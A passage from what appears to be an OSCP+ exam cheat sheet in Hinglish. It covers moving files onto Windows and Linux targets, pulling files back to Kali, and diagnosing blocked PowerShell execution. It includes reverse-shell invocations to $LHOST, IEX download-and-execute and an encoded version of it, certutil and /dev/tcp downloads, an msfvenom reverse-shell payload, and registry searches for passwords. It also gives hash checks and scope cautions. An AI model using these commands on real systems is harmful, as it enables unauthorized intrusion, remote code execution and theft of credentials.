+grep -n 'function Invoke-PowerShellTcp' Shells/Invoke-PowerShellTcp.ps1
+# Sirf wahi serve karo jo in-scope Windows target ke liye zaroori hai:
+cd Shells
+sha256sum Invoke-PowerShellTcp.ps1   # 0f1e223eaf8b6d71f65960f8b9e14c98ba62e585334a6349bcd02216f4415868 hona chahiye (pinned commit, 2 Dec 2026 verified)
+python3 -m http.server 8000 --bind "$LHOST"
+# Alag Kali terminal (allowed shell handler chuno):
+# Listener port = invoke port = $LPORT (yahan 4444) — invoke karne se PEHLE prove karo:
+rlwrap nc -lvnp $LPORT
+ss -lntp | grep ":$LPORT" || echo "LISTENER NOT UP — do not invoke on the target yet"
+</code></pre>
+<pre class="ref-code"><code class="language-powershell"># Authorized PowerShell execution wale Windows target par:
+# PEHLE disk par download karo taaki hash check ho sake — unverified remote script
+# IEX mat karo (plain-HTTP IEX is file ka sabse risky transfer hai).
+# Expected SHA-256 (pinned commit, 2 Dec 2026 verified):
+# 0f1e223eaf8b6d71f65960f8b9e14c98ba62e585334a6349bcd02216f4415868
+(New-Object System.Net.WebClient).DownloadFile('http://$LHOST:8000/Invoke-PowerShellTcp.ps1','C:\Users\Public\Invoke-PowerShellTcp.ps1')
+Get-FileHash C:\Users\Public\Invoke-PowerShellTcp.ps1 -Algorithm SHA256   # upar wale hash se match hona chahiye; na ho to ruko
+. C:\Users\Public\Invoke-PowerShellTcp.ps1
+# Explicitly invoke karo; sirf import karne se shell nahi banta.
+# Listener port = invoke port = $LPORT — listener pehle se proved up hona chahiye (upar dekho).
+Invoke-PowerShellTcp -Reverse -IPAddress $LHOST -Port $LPORT
+</code></pre>
+<p><strong>Failure checks:</strong> $LHOST ko apne reachable Kali/tunnel address par set karo; listener port tak egress, Windows PowerShell ki availability, aur kya host protections ne script execution block kiya — ye sab confirm karo. Jab aam built-in PowerShell / WinRM / SMB route kaam kare to usi ko pehle rakho; default me security controls disable mat karo.</p>
+</details>
+<details id="ref-15-2-download-on-windows-every-method">
+<summary>▣ 15.2 Windows Par Download --- Har Method</summary>
+<p><code>[TRANSFER:WINDOWS]</code></p>
+<pre class="ref-code"><code class="language-powershell"># ── POWERSHELL (sabse reliable) ──
+# HAR METHOD KE BAAD VERIFY KARO: Kali par pehle `sha256sum file.exe` chalao aur
+# hash record karo; target par `Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256` chalao
+# aur compare karo. Truncated ya AV-mangled download kabhi bina check execute mat karo.
+# Method 1: WebClient
+(New-Object System.Net.WebClient).DownloadFile("http://$LHOST/file.exe","C:\Users\Public\file.exe")
+Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
+# Method 2: iwr
+iwr -Uri "http://$LHOST/file.exe" -OutFile "C:\Users\Public\file.exe" -UseBasicParsing
+Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
+# Method 3: In-memory (DISK WRITE NAHI) — is file ka sabse risky transfer:
+# script ka hash Kali par PEHLE verify karo; warna IEX unverified remote code chalata hai.
+IEX(New-Object Net.WebClient).DownloadString("http://$LHOST/script.ps1")
+# Method 4: Encoded download+exec — EK self-contained block: teeno lines
+# EK PowerShell session me paste karo; $c is block me set hota hai, isliye fresh shell me
+# dobara chalane se value nahi khoti (purana form pehle step me set $c use karta tha,
+# aur yahan bare placeholder tha). -enc line usi session se chalao
+# jisne $c/$b64 set kiya — cmd se $b64 exist hi nahi karta.
+$c = "IEX (New-Object Net.WebClient).DownloadString('http://$LHOST/script.ps1')"
+$b64 = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($c))
+powershell -enc $b64
+
+# ── CMD BUILT-INS ──
+# Certutil (baad me cache saaf karo):
+certutil.exe -urlcache -split -f "http://$LHOST/file.exe" C:\Users\Public\file.exe
+Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
+certutil.exe -urlcache -delete
+# BITS — Start-BitsTransfer prefer karo (bitsadmin deprecated hai); unique job name:
+Start-BitsTransfer -Source "http://$LHOST/file.exe" -Destination "C:\Users\Public\file.exe"
+Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
+# curl (Win10+):
+curl.exe http://$LHOST/file.exe -o C:\Users\Public\file.exe
+Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
+# SMB se — §15.1 SMB server PEHLE start karo, phir copy karo:
+copy \\$LHOST\share\file.exe C:\Users\Public\file.exe
+Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
+
+# ── BASE64 (network nahi chahiye) ──
+# SIZE GATE: sirf ~200 KB se chhoti files ke liye — Kali par pehle `wc -c file.exe` check karo.
+# Multi-MB binary multi-MB paste ban jata hai jo PowerShell/command-line
+# limits se bada hota hai aur chup-chaap truncate ho jata hai. Likhne ke baad length + hash verify karo.
+# Attacker:
+wc -c file.exe
+base64 -w 0 file.exe; echo
+# Target (PowerShell):
+$b = "PASTE_BASE64_HERE"
+$b.Length   # Kali-side base64 length ke against sanity check
+[IO.File]::WriteAllBytes("C:\Users\Public\file.exe",[Convert]::FromBase64String($b))
+Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
+</code></pre>
+</details>
+<details id="ref-15-3-download-on-linux-every-method">
+<summary>🐧 15.3 Linux Par Download --- Har Method</summary>
+<p><code>[TRANSFER:LINUX]</code></p>
+<pre class="ref-code"><code class="language-bash"># HAR METHOD KE BAAD VERIFY KARO: Kali par pehle `sha256sum file` chalao aur
+# hash record karo; target par `sha256sum /tmp/file` chalao aur execute karne se pehle compare karo.
+wget http://$LHOST/file -O /tmp/file
+curl http://$LHOST/file -o /tmp/file
+# curl -sk use mat karo (ye HTTPS ki ekmatra integrity check band kar deta hai).
+# Sirf apne §15.1 server ke against, aur baad me hash check ke saath:
+#   curl -k https://$LHOST:8443/file -o /tmp/file
+sha256sum /tmp/file
+
+# /dev/tcp (bash built-in — tools nahi chahiye!):
+# Header-aware strip: pehli blank line par kaato, fixed header count kabhi assume mat karo
+# (purana `tail -n +7` binary ko kharab kar deta hai jab bhi server extra headers bhejta hai).
+exec 3&lt;&gt;/dev/tcp/$LHOST/8080
+printf "GET /file HTTP/1.0\r\nHost: $LHOST\r\n\r\n" &gt;&amp;3
+awk 'BEGIN{f=0} /^\r?$/{if(!f){f=1;next}} f{print}' &lt;&amp;3 &gt; /tmp/file
+exec 3&gt;&amp;-
+sha256sum /tmp/file
+
+# Python (urlretrieve Python 3.13 me hata diya gaya — urlopen use karo):
+python3 -c "import urllib.request; open('/tmp/file','wb').write(urllib.request.urlopen('http://$LHOST/file').read())"
+sha256sum /tmp/file
+
+# SCP (agar SSH access hai):
+REMOTE_PATH='<path-on-remote-host>'  # e.g. /home/user/file — pehle ye set karo, neeche wali scp lines ise use karti hain
+scp "$USER@$LHOST:$REMOTE_PATH" /tmp/file
+# Key ke saath: key pehle mode 600 honi chahiye:
+chmod 600 key
+scp -i key "$USER@$LHOST:$REMOTE_PATH" /tmp/file
+sha256sum /tmp/file
+</code></pre>
+</details>
+<details id="ref-15-4-exfiltration-get-files-back-to-kali">
+<summary>📤 15.4 Zaroori File Lena --- RULE-SENSITIVE</summary>
+<div class="privacy" style="margin:10px 0"><strong>Current OSCP+ rule:</strong> exam environment se applications, files, ya source code apni local machine par download mat karo, jab tak woh file target ko compromise karne ke liye zaroori na ho. Objective poora hone ke baad local copy delete kar do. Pehle file ko wahin padhna/search karna prefer karo.</div>
+<pre class="ref-code"><code class="language-bash"># 1) PEHLE: jab bhi mumkin ho remotely/in-place inspect karo
+sed -n '1,160p' <config-path-on-target>  # recon ke asli path se badlo — literal /path/to/* kabhi paste mat karo
+grep -RniE 'pass|secret|token|key|jdbc|connection' <app-path-on-target> 2&gt;/dev/null
+
+# 2) SIRF TAB JAB EXACT FILE COMPROMISE KE LIYE ZAROORI HO:
+# Transfer se PEHLE TARGET-side hash record karo, phir baad me compare karo — bina
+# reference value wala hash kuch prove nahi karta:
+#   target par: sha256sum /absolute/path/to/NECESSARY_FILE   (Linux)
+#   target par: Get-FileHash C:\absolute\path\NECESSARY_FILE -Algorithm SHA256   (Windows)
+# Kali -&gt; EK justified Linux file retrieve karo
+mkdir -p loot/necessary
+scp "$USER@$TARGET:/absolute/path/to/NECESSARY_FILE" loot/necessary/
+sha256sum loot/necessary/NECESSARY_FILE   # upar record kiye target-side hash se match hona chahiye
+
+# Windows / Evil-WinRM -&gt; EK justified file retrieve karo
+# (local path forward slashes use karta hai — backslashes Kali par fail hote hain ya galat jagah girte hain):
+download C:\absolute\path\NECESSARY_FILE loot/necessary/NECESSARY_FILE
+
+# Record karo local copy KYUN zaroori thi aur kis target se aayi.
+# Objective poora hone ke baad local exam-environment copy delete karo:
+rm -f loot/necessary/NECESSARY_FILE
+ls loot/necessary/   # verify karo copy sach me gayab hai
+</code></pre>
+<p><strong>Ise collection/exfiltration checklist ki tarah mat use karo.</strong> Recursive home/profile/share downloads, bulk archives, database dumps, ya “sab kuch utha lo, baad me grep karenge” wale behavior se bacho. Sirf minimum exact artifact lo, woh bhi tab jab woh compromise ke liye zaroori ho.</p>
+</details>
+<hr/>
+<h2 id="ref-16-execution-constraints-defensive-friction">16. EXECUTION CONSTRAINTS &amp; DEFENSIVE FRICTION (rukawatein aur defensive adchan)</h2>
+<p><strong>Goal:</strong> pata karo ki <em>kyon</em> ek sahi action fail hua, phir sabse chhota compatible path chuno. “Disable Defender / bypass AMSI” ko default hypothesis mat banao. Agar tumhare paas pehle se Administrator/SYSTEM hai, to host ki security state badalne se pehle evidence bank kar lo.</p>
+<details id="ref-16-1-disable-bypass-windows-defender">
+<summary>🧭 16.1 Kuch Bhi Badalne Se Pehle Rukawat Ko Diagnose Karo</summary>
+<pre class="ref-code"><code class="language-powershell"># Identity / architecture / PowerShell mode
+whoami /all
+[Environment]::Is64BitProcess
+$PSVersionTable
+$ExecutionContext.SessionState.LanguageMode
+Get-ExecutionPolicy -List
+
+# Defensive state — SIRF READ KARO
+Get-MpComputerStatus | Select-Object AMServiceEnabled,AntivirusEnabled,RealTimeProtectionEnabled,BehaviorMonitorEnabled
+Get-AppLockerPolicy -Effective | Select-Object -ExpandProperty RuleCollections   # admin chahiye — error aaye to skip karo aur iske badle whoami /priv + $ExecutionContext.SessionState.LanguageMode use karo
+
+# Milne wale interpreters / transfer helpers
+where.exe powershell
+where.exe pwsh
+where.exe cmd
+where.exe certutil
+where.exe curl
+where.exe bitsadmin
+Get-Command powershell,pwsh,cmd,certutil,curl -ErrorAction SilentlyContinue</code></pre>
+<p><strong>Pehle classify karo:</strong> execution policy, Constrained Language/AppLocker/WDAC, AMSI/Defender detection, galat architecture, filesystem ACL, missing interpreter, transfer failure, ya bas ek galat command. Exact error text sambhal kar rakho.</p>
+</details>
+<details id="ref-16-2-amsi-bypass">
+<summary>🧰 16.2 Sabse Chhota Fallback Path</summary>
+<pre class="ref-code"><code class="language-powershell"># ExecutionPolicy Defender/AMSI jaisi cheez nahi hai. Pehle se transfer ki script ke liye:
+powershell.exe -NoProfile -ExecutionPolicy Bypass -File .\script.ps1
+
+# Native ya manual fallbacks
+whoami /all
+sc query
+# Scoped: ek baar me EK task/service query karo — poora verbose dump screen
+# bhar deta hai aur minutes leta hai. Dump 60 s se aage jaye to Ctrl-C karke scope karo.
+schtasks /query /tn &lt;task-name-from-a-listing&gt; /fo LIST /v
+cmdkey /list
+netstat -ano
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
+reg query "HKLM\SYSTEM\CurrentControlSet\Services\&lt;service-name-from-sc-query&gt;" /v ImagePath
+
+# Architecture confirm karo (WMIC naye Windows par deprecated/absent hai — use mat karo):
+Get-CimInstance Win32_OperatingSystem | Select-Object OSArchitecture
+$env:PROCESSOR_ARCHITECTURE</code></pre>
+<p><strong>Preference ka order:</strong> native/manual check → pehle se maujood alternate interpreter/client → architecture-correct binary → sirf tab ek narrowly justified, reversible state change. Kisi bhi mutation ke liye original state aur wajah record karo.</p>
+</details>
+<details id="ref-16-3-payload-obfuscation-techniques">
+<summary>🧪 16.3 Payload / Shell Troubleshooting Bina “Evasion Roulette” Ke</summary>
+<pre class="ref-code"><code class="language-bash"># Pehle boring failure modes verify karo ($LHOST/$LPORT/$TARGET §14.0 me defined hain)
+file payload.exe
+sha256sum payload.exe
+python3 -m http.server 8000 --bind "$LHOST" --directory .
+ss -lntp | grep ":$LPORT"
+ip route get $TARGET
+
+# Preferred general Windows command-shell payload; x64-specific sirf tab jab zaroori ho.
+msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f exe -o shell.exe
+# Listener ke bina payload kahin nahi jata — delivery se PEHLE handler start karo:
+#   msfconsole -x "use exploit/multi/handler; set payload windows/shell_reverse_tcp; set LHOST $LHOST; set LPORT $LPORT; run"
+#   (ya: nc -lvnp $LPORT)
+# Payload deliver karne se pehle verify karo handler listening hai:
+ss -lntp | grep ":$LPORT" || echo "NO HANDLER LISTENING — do not deliver shell.exe yet"</code></pre>
+<p>Agar payload remove ya block ho jaye, to exact symptom note karo aur delivery/execution primitive par dobara socho. Repacking, encoder chains, memory patches aur bade paimane par security controls disable karna — ye exam-time debugging ki kharab default strategies hain.</p>
+</details>
+<details id="ref-16-4-constrained-language-mode-bypass">
+<summary>🔒 16.4 Constrained PowerShell — Pehle Prove Karo, Phir Tools Badlo</summary>
+<pre class="ref-code"><code class="language-powershell">$ExecutionContext.SessionState.LanguageMode
+Get-ExecutionPolicy -List
+Get-AppLockerPolicy -Effective | Select-Object -ExpandProperty RuleCollections   # admin chahiye — error aaye to skip karo aur iske badle whoami /priv + $ExecutionContext.SessionState.LanguageMode use karo
+
+whoami /priv
+whoami /groups
+net user
+net localgroup administrators
+sc qc &lt;SERVICE&gt;
+# Scoped: poori-hive recursive searches minutes leti hain aur screen bhar deti hain.
+# Pehle ek named task/key query karo; search 60 s se aage jaye to Ctrl-C karke scope karo.
+schtasks /query /tn &lt;task-name-from-a-listing&gt; /fo LIST /v
+reg query HKCU\SOFTWARE /f password /t REG_SZ /s
+reg query HKLM\SOFTWARE /f password /t REG_SZ /s</code></pre>
+<p>Ye mat maano ki “PowerShell fail hua” ka matlab hai “AMSI bypass dhoondho.” Pehle ye decide karo ki tumhe PowerShell chahiye bhi ya nahi.</p>
+</details>
+<hr/>
